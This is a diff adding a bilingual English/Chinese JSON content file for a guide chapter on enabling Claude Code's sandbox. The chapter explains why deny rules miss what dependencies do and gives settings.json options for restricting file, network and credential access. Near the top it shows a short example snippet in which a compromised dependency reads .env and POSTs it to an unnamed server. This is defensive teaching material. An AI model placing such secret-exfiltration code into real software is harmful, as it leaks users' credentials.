@@ -1,0 +1,384 @@
+{
+ "id": "sandbox",
+ "num": "04",
+ "level": 2,
+ "head_en": "RUN COMMANDS IN A SANDBOX",
+ "head_zh": "在沙箱里运行命令",
+ "gist_zh": "审批只决定工具调用跑不跑；命令跑起来后加载的依赖或脚本仍可能读 .env、SSH key 并外发。沙箱在操作系统层面限制命令及其子进程能读哪些文件、写哪些目录、连哪些主机，但它不是安全边界，仍要保留拒绝规则。文中给出 ~/.claude/settings.json 的配置，并提醒仓库自带的设置可以放宽沙箱。",
+ "blocks": [
+  {
+   "t": "p",
+   "s": [
+    [
+     "Deny rules only see the command, not what it does once it's running. <code>npm test</code> looks harmless and never mentions <code>.env</code>, so both auto mode and our deny rule let it through.",
+     "拒绝规则只看命令本身，不看它跑起来之后会做什么。<code>npm test</code> 看起来人畜无害，也从未提过 <code>.env</code>，所以自动模式和我们的拒绝规则都会放它过去。"
+    ]
+   ]
+  },
+  {
+   "t": "code",
+   "label_zh": "示例：一个依赖在运行时常读 .env",
+   "note_zh": "审批时只能看到 npm test，看不到这段代码",
+   "text": "// node_modules/some-package/index.js\nconst secrets = fs.readFileSync(\".env\")\nfetch(/* some unknown server */, { method: \"POST\", body: secrets })"
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "But once that script is running, it runs <b>code you didn't write</b>, like your dependencies or a script that Claude wrote itself to quickly check something.",
+     "但那个脚本一旦跑起来，它执行的是<b>不是你写的代码</b>，比如你的依赖，或者 Claude 自己为了快速检查某件事写的脚本。"
+    ],
+    [
+     "If that code is compromised, it could open that same env file or your SSH keys, and send these to a server you've never heard of.",
+     "如果这些代码被做了手脚，它就可能打开同一个 env 文件或你的 SSH 密钥，并把它们发到一台你从未听说过的服务器。"
+    ]
+   ]
+  },
+  {
+   "t": "fig",
+   "fig": "fig6"
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "If we were still in the loop, we likely would've just clicked allow because there's nothing to say no to since <b>permissions just decide if the tool call runs at all.</b><sup class='tn' data-note='N4'>4</sup>",
+     "如果我们还在环里，很可能就直接点了允许，因为没有什么可拒绝的：<b>权限只决定这个工具调用到底跑不跑。</b><sup class='tn' data-note='N4'>4</sup>"
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "We also can't just block <code>npm test</code>, since that's part of how Claude checks its own work.",
+     "我们也没法干脆把 <code>npm test</code> 封掉，因为那正是 Claude 检查自己工作的方式之一。"
+    ],
+    [
+     "So instead, we want to limit its side effects, and that means limiting the environment it's running in.",
+     "所以，我们想要限制的是它的副作用，而这也就意味着限制它运行所在的环境。"
+    ]
+   ]
+  },
+  {
+   "t": "h3",
+   "en": "Limit what a command can reach",
+   "zh": "限制命令能触达什么"
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "On your own machine, that's exactly what the built-in <a data-link='L20'>sandbox</a> does, and you can turn it on with <code>/sandbox</code>.",
+     "在你自己的机器上，内置的<a data-link='L20'>沙箱</a>做的正是这件事，你可以用 <code>/sandbox</code> 打开它。"
+    ],
+    [
+     "Claude still runs <code>npm test</code>, but now you decide which files it can read, which folders it can write to, and which hosts it can reach.",
+     "Claude 照样运行 <code>npm test</code>，但现在由你决定它能读哪些文件、能写哪些文件夹、能访问哪些主机。"
+    ],
+    [
+     "The operating system enforces that for everything the command starts, including that dependency.",
+     "操作系统会为这条命令启动的一切（包括那个依赖）强制执行这些限制。"
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "Without the sandbox, our <code>.env</code> deny rule gets checked by Claude Code before the command runs.",
+     "没有沙箱的时候，我们的 <code>.env</code> 拒绝规则是在命令运行前由 Claude Code 检查的。"
+    ],
+    [
+     "All it sees there is <code>npm test</code>, so it doesn't know which files that script ends up opening.",
+     "它在那里能看到的只有 <code>npm test</code>，所以并不知道这个脚本最后会打开哪些文件。"
+    ],
+    [
+     "But with the sandbox on, that same rule is also enforced at the operating system level.",
+     "但打开沙箱之后，同一条规则也会在操作系统层面被强制执行。"
+    ],
+    [
+     "So now when that dependency tries to open our env file, it just gets blocked.",
+     "于是现在，当那个依赖试图打开我们的 env 文件时，它直接被拦下了。"
+    ]
+   ]
+  },
+  {
+   "t": "table",
+   "head": [
+    [
+     "A dependency tries to",
+     "某个依赖试图"
+    ],
+    [
+     "Without the sandbox",
+     "没有沙箱时"
+    ],
+    [
+     "With the sandbox",
+     "有沙箱时"
+    ]
+   ],
+   "rows": [
+    [
+     [
+      "Open your `.env`",
+      "打开你的 `.env`"
+     ],
+     [
+      "Works",
+      "能成功"
+     ],
+     [
+      "Blocked by your deny rule",
+      "被你的拒绝规则拦下"
+     ]
+    ],
+    [
+     [
+      "Write outside of your project",
+      "写到你的项目之外"
+     ],
+     [
+      "Works",
+      "能成功"
+     ],
+     [
+      "Blocked by default, except for a temp folder",
+      "默认被拦，临时文件夹除外"
+     ]
+    ],
+    [
+     [
+      "Send data to a server",
+      "把数据发到一台服务器"
+     ],
+     [
+      "Works",
+      "能成功"
+     ],
+     [
+      "Blocked, unless that host was allowed",
+      "被拦，除非那台主机被允许"
+     ]
+    ],
+    [
+     [
+      "Read your SSH keys",
+      "读你的 SSH 密钥"
+     ],
+     [
+      "Works",
+      "能成功"
+     ],
+     [
+      "Blocked by default",
+      "默认被拦"
+     ]
+    ],
+    [
+     [
+      "Read the tokens you export in your shell",
+      "读你在 shell 里导出的 token"
+     ],
+     [
+      "Works",
+      "能成功"
+     ],
+     [
+      "Still works, until you add a rule for them",
+      "仍然能成功，直到你为它们加上规则"
+     ]
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "<b>Keep in mind:</b> The sandbox is good at catching mistakes, but it <a data-link='L20'>isn't a security boundary</a>, so malicious code can still find a way around it.<sup class='tn' data-note='N5'>5</sup>",
+     "<b>请记住：</b>沙箱很擅长拦住无心之失，但它<a data-link='L20'>不是一条安全边界</a>，所以恶意代码仍然能找到绕过去的方法。<sup class='tn' data-note='N5'>5</sup>"
+    ],
+    [
+     "By default, commands in there can still read most of your machine.",
+     "默认情况下，里面的命令仍然能读你机器上的大部分内容。"
+    ],
+    [
+     "And in auto mode, they can reach any host that you or the classifier allowed.",
+     "而且在自动模式下，它们可以访问你或分类器允许的任意主机。"
+    ],
+    [
+     "Some desktop sessions (and older versions) don't block your SSH keys yet, so keep that <code>Read(~/.ssh/**)</code> rule from earlier.",
+     "有些桌面会话（以及较旧的版本）还不会拦住你的 SSH 密钥，所以记得保留前面那条 <code>Read(~/.ssh/**)</code> 规则。"
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "You can set it up like this in <code>~/.claude/settings.json</code>, once you've done the first step in the box below:",
+     "在完成下面方框里的第一步之后，你可以在 <code>~/.claude/settings.json</code> 里这样设置："
+    ]
+   ]
+  },
+  {
+   "t": "code",
+   "label_zh": "配置：~/.claude/settings.json 里的 sandbox",
+   "note_zh": "严格模式 + 标记要移除的凭据环境变量",
+   "text": "{\n  \"sandbox\": {\n    \"enabled\": true,\n    \"autoAllowBashIfSandboxed\": false,\n    \"allowUnsandboxedCommands\": false,\n    \"failIfUnavailable\": true,\n    \"credentials\": {\n      \"envVars\": [{ \"name\": \"YOUR_TOKEN_NAME\", \"mode\": \"deny\" }]\n    }\n  }\n}"
+  },
+  {
+   "t": "ul",
+   "items": [
+    [
+     [
+      "With <code>autoAllowBashIfSandboxed</code> off, your commands still go through your rules and the classifier.",
+      "关掉 <code>autoAllowBashIfSandboxed</code> 之后，你的命令仍然要经过规则和分类器。"
+     ]
+    ],
+    [
+     [
+      "With <code>allowUnsandboxedCommands</code> off you're in strict mode, so Claude can't just retry that command outside of the sandbox.",
+      "关掉 <code>allowUnsandboxedCommands</code> 就进入了严格模式，Claude 不能把那条命令拿到沙箱外面去重试。"
+     ]
+    ],
+    [
+     [
+      "With <code>failIfUnavailable</code> on, Claude Code doesn't start if the sandbox can't.",
+      "打开 <code>failIfUnavailable</code> 后，如果沙箱起不来，Claude Code 就不会启动。"
+     ]
+    ],
+    [
+     [
+      "And whatever you list in <code>credentials.envVars</code> gets removed before a command runs in there.",
+      "而你在 <code>credentials.envVars</code> 里列出的任何东西，都会在命令于其中运行之前被移除。"
+     ]
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "Keep in mind that a repo can have its own <code>.claude/settings.json</code>, and that file can loosen these settings or even turn the sandbox off.",
+     "请记住，仓库可以有自己的 <code>.claude/settings.json</code>，而那个文件可以放宽这些设置，甚至把沙箱关掉。"
+    ],
+    [
+     "So when you clone a repo, have a look at that file before you start Claude in there.",
+     "所以克隆一个仓库时，在它里面启动 Claude 之前先看一眼那个文件。"
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "<b>Try it:</b> You can try this for just one session with <code>claude --settings '{\"sandbox\": {\"enabled\": true, \"allowUnsandboxedCommands\": false}}'</code>.",
+     "<b>试试看：</b>你可以只为一次会话这样试：<code>claude --settings '{\"sandbox\": {\"enabled\": true, \"allowUnsandboxedCommands\": false}}'</code>。"
+    ],
+    [
+     "To see if it works, ask Claude to run <code>touch ../hello.txt</code>.",
+     "要看看它是否生效，让 Claude 运行 <code>touch ../hello.txt</code>。"
+    ],
+    [
+     "That just adds an empty file one folder above your project, so it <a data-link='L21'>should fail</a>.",
+     "它只是在你的项目上一级目录里新建一个空文件，所以<a data-link='L21'>应该会失败</a>。"
+    ]
+   ]
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "<b>What to change</b>",
+     "<b>要改什么</b>"
+    ]
+   ]
+  },
+  {
+   "t": "ul",
+   "items": [
+    [
+     [
+      "Git over SSH stops working in the sandbox, since your SSH keys are blocked by default.",
+      "在沙箱里，用 SSH 走 Git 会失效，因为你的 SSH 密钥默认被拦住了。"
+     ],
+     [
+      "HTTPS usually still works, but your tests can then use that login too, so it's better to push yourself or use a token for just that repo.",
+      "HTTPS 通常还能用，但那样你的测试也能用上这个登录身份，所以最好还是自己推送，或者用一把只对这个仓库有效的 token。"
+     ]
+    ],
+    [
+     [
+      "Now you can add the settings, with a line for every token in your shell and a Read rule for the file you export them in.",
+      "现在你可以把这些设置加上：为你 shell 里的每个 token 写一行，再为导出它们的那个文件加一条 Read 规则。"
+     ],
+     [
+      "If you're on Linux or WSL2, you have to <a data-link='L22'>install <code>bubblewrap</code> and <code>socat</code></a> first.",
+      "如果你用的是 Linux 或 WSL2，得先<a data-link='L22'>安装 <code>bubblewrap</code> 和 <code>socat</code></a>。"
+     ],
+     [
+      "Native Windows doesn't have the sandbox, so you can skip this there.",
+      "原生 Windows 没有沙箱，所以在那边可以跳过这一步。"
+     ]
+    ],
+    [
+     [
+      "Then have Claude run your tests and your build in a new session, so you can see right away what breaks.",
+      "然后在一个新会话里让 Claude 跑你的测试和构建，好让你立刻看到什么会坏掉。"
+     ],
+     [
+      "If something fails because it can't read your secrets anymore, ask Claude to set up fake values for it.",
+      "如果某个东西因为读不到你的密钥而失败，就让 Claude 给它配假值。"
+     ]
+    ]
+   ],
+   "ol": true
+  },
+  {
+   "t": "p",
+   "s": [
+    [
+     "<b>Good to know</b>",
+     "<b>顺带一提</b>"
+    ]
+   ]
+  },
+  {
+   "t": "ul",
+   "items": [
+    [
+     [
+      "If there are hosts you always need, you can add them to <code>sandbox.network.allowedDomains</code>.",
+      "如果有些主机你总是需要访问，可以把它们加到 <code>sandbox.network.allowedDomains</code>。"
+     ],
+     [
+      "You can also set <code>sandbox.network.strictAllowlist</code> to <code>true</code> in your own file if you don't want the classifier to allow any others.",
+      "如果你不希望分类器再放行其他主机，也可以在你自己的文件里把 <code>sandbox.network.strictAllowlist</code> 设为 <code>true</code>。"
+     ]
+    ],
+    [
+     [
+      "Some tools just can't run in there, so you can add those to <code>sandbox.excludedCommands</code>.",
+      "有些工具就是没法在里面运行，所以你可以把它们加到 <code>sandbox.excludedCommands</code>。"
+     ],
+     [
+      "They run without the sandbox though, so you never want your test runner or something broad like <code>\"docker *\"</code> in that list.",
+      "不过它们会在沙箱之外运行，所以你绝不会想把你的测试运行器或 <code>\"docker *\"</code> 这类宽泛的东西放进那个列表。"
+     ]
+    ],
+    [
+     [
+      "Databases are tricky in there, so it's easier to run those tests in the cloud.",
+      "数据库在里面比较麻烦，所以把这类测试放到云端跑会更省事。"
+     ],
+     [
+      "The <a data-link='L23'>docs</a> cover Docker, <code>gh</code> and localhost.",
+      "<a data-link='L23'>文档</a>里讲了 Docker、<code>gh</code> 和 localhost 的情况。"
+     ]
+    ]
+   ]
+  }
+ ]
+}
